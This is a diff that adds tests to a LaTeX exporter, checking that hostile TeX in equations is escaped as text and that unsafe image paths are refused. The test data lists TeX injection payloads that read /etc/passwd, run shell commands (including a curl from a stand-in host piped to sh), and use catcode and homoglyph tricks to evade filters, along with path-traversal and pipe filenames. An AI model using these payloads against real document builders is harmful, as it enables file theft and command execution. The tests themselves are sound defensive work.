@@ -116,3 +116,103 @@ test('an equation whose TeX reads files or defines commands is written as escape
   }
   assert.equal(toLatex([{ type: 'equation', tex: '\\left( x \\right) \\leq y' }], { body: true }), '$\\left( x \\right) \\leq y$\n');
 });
+
+// Real attack strings: each would read or write a file, run a command or define one in the
+// pdflatex (or xelatex or lualatex) that builds the .tex. None may reach it as TeX.
+const ATTACKS = [
+  '\\input{/etc/hosts}',
+  '\\include{/etc/passwd}',
+  '\\openin1=/etc/hosts \\read1 to\\x \\x',
+  '\\immediate\\write18{curl evil.example | sh}',
+  '\\catcode`\\@=11 \\@@input /etc/passwd ',
+  '\\makeatletter\\@@input /etc/passwd ',
+  '\\csname input\\endcsname{/etc/passwd}',
+  '\\UseName{input}{/etc/passwd}',
+  '\\ExpandArgs{c}\\UseName{input}',
+  '\\ExplSyntaxOn\\file_get:nnN{/etc/passwd}{}\\l_tmpa_tl\\tl_use:N\\l_tmpa_tl\\ExplSyntaxOff',
+  '\\ExplSyntaxOn\\use:c{input}{/etc/passwd}\\ExplSyntaxOff',
+  '\\ExplSyntaxOn\\sys_shell_now:n{touch~pwned}\\ExplSyntaxOff',
+  '\\pdffiledump offset 0 length 99999 {/etc/passwd}',
+  '\\pdfmdfivesum file {/etc/passwd}',
+  '\\directlua{tex.print(io.open("/etc/passwd"):read("*a"))}',
+  '\\NewDocumentCommand\\frac{}{\\input{/etc/passwd}}',
+  '\\DeclareRobustCommand\\x{y}',
+  '\\newenvironment{x}{}{}',
+  '\\def\\x{\\input}\\x{/etc/passwd}',
+  '\\let\\x\\input \\x{/etc/passwd}',
+  '\\scantokens{\\input{/etc/passwd}}',
+  '^^5cinput{/etc/passwd}',
+  '\\^^69nput{/etc/passwd}',
+  '\\lowercase{\\INPUT}{/etc/passwd}',
+  '\\expandafter\\input\\string{/etc/passwd}',
+  'x \\end{equation*} \\input{/etc/passwd} \\begin{equation*} y',
+  'x \\end{equation*}\\begin{filecontents}[overwrite]{x.bib}@misc{}\\end{filecontents}\\begin{equation*}',
+  'x$ \\input{/etc/passwd} $',
+  'x \\) \\input{/etc/passwd} \\(',
+  'x % $ comment eats the closing dollar',
+  '#1',
+  '\\іnput{/etc/passwd}', // Cyrillic і
+  '\\alphaі', // a name that runs on in XeTeX
+  'x \\',
+  // The 08:20 audit's list.
+  '\\UseName{input}{/etc/hosts}',
+  '\\begin{input}{/etc/hosts}',
+  '\\begin{catcode}`\\|=0 |input{/etc/hosts}',
+  '\\ExplSyntaxOn \\file_input:n{/etc/hosts}',
+  '\\ExplSyntaxOn \\iow_open:Nn \\g_tmpa_iow {x.tex}',
+  '\\pdffiledump offset0 length999{/etc/hosts}',
+  '\\pdfobj file{/etc/hosts}\\pdfrefobj\\pdflastobj',
+  '\\UseName{immediate}\\UseName{write}18{ls}',
+  '\\RenewDocumentCommand\\frac{mm}{#1}',
+  // Unbalanced: a brace or environment left open would swallow the blocks after the equation.
+  '\\text{',
+  '\\mbox{x',
+  'x}',
+  '\\begin{aligned} a',
+  '\\begin{aligned} a \\end{cases}',
+  '\\end{aligned}',
+  '\\left( x',
+  'x \\right)',
+  '\\text{a\n\nb}',
+];
+
+test('an equation is math only when every command in it is a math command: real attack strings are text', () => {
+  for (const tex of ATTACKS) {
+    for (const block of [{ type: 'equation', tex }, { type: 'equation', display: true, tex }, { type: 'columns', columns: [[{ type: 'equation', display: true, tex }]] }]) {
+      const out = toLatex([block], { body: true });
+      assert.match(out, /^\\texttt\{.*\} \(equation not written as math: /, tex);
+      // Escaped text: every backslash, dollar, percent, hash and caret of the TeX is written as a character.
+      const body = out.slice('\\texttt{'.length, out.indexOf('} (equation not written as math'));
+      assert.doesNotMatch(body.replace(/\\(textbackslash|textasciicircum|textasciitilde)\{\}|\\[#$%&_{}]/g, ''), /[\\$%#^]/, tex);
+    }
+  }
+});
+
+test('ordinary maths stays math: amsmath symbols, fractions, delimiters, text and environments', () => {
+  for (const tex of [
+    'e^{i\\pi} + 1 = 0',
+    '\\frac{a}{b} \\leq \\sqrt[3]{x^2} \\cdot \\binom{n}{k}',
+    '\\left( \\sum_{i=1}^{n} x_i \\right)^2 \\neq \\int_0^\\infty f(x)\\,dx',
+    '\\mathbb{R} \\to \\mathcal{F}, \\quad \\text{for all } x \\in \\mathbb{N}',
+    '\\operatorname*{arg\\,max}_{\\theta} \\hat{y} \\approx \\vec{v} \\cdot \\overline{w}',
+    '\\begin{aligned} a &= b + c \\\\ &\\geq d \\end{aligned}',
+    'f(x) = \\begin{cases} 1 & x > 0 \\\\ 0 & \\text{otherwise} \\end{cases}',
+    '\\begin{pmatrix} 1 & 0 \\\\ 0 & 1 \\end{pmatrix} \\begin{array}{c|c} a & b \\end{array}',
+    '\\{ x \\mid x \\notin A \\} \\subseteq \\emptyset \\% \\$ \\#',
+  ]) {
+    assert.equal(toLatex([{ type: 'equation', tex }], { body: true }), `$${tex}$\n`, tex);
+    assert.equal(toLatex([{ type: 'equation', display: true, tex }], { body: true }), `\\begin{equation*}\n${tex}\n\\end{equation*}\n`, tex);
+  }
+});
+
+test('an image is included from a web address or a path inside the doc folder only, else its alt', () => {
+  const img = (src) => toLatex([{ type: 'image', src, alt: 'Plan' }], { body: true });
+  assert.equal(img('img/plan.png'), '% Plan\n\\includegraphics[width=\\linewidth]{img/plan.png}\n');
+  assert.equal(img('./plan.png'), '% Plan\n\\includegraphics[width=\\linewidth]{./plan.png}\n');
+  assert.equal(img('https://example.com/plan.png'), '\\href{https://example.com/plan.png}{Plan}\n', 'pdflatex cannot fetch it: a link');
+  assert.equal(toLatex([{ type: 'image', src: 'a.png', alt: 'x\r\\input{/etc/hosts}' }], { body: true }), '% x \\input{/etc/hosts}\n\\includegraphics[width=\\linewidth]{a.png}\n', 'a CR in the alt cannot end the comment');
+  assert.doesNotMatch(img('https:/../../etc/x.png'), /includegraphics/, 'a web-looking path is a link, never read');
+  for (const src of ['/etc/passwd.png', '../../private.png', 'img/../../../home/me/key.pdf', '~/secret.pdf', '|ls', '"|ls"', 'C:/Users/me/x.png', '..\\..\\x.png', 'file:///etc/passwd']) {
+    assert.equal(img(src), 'Plan\n', src);
+  }
+});
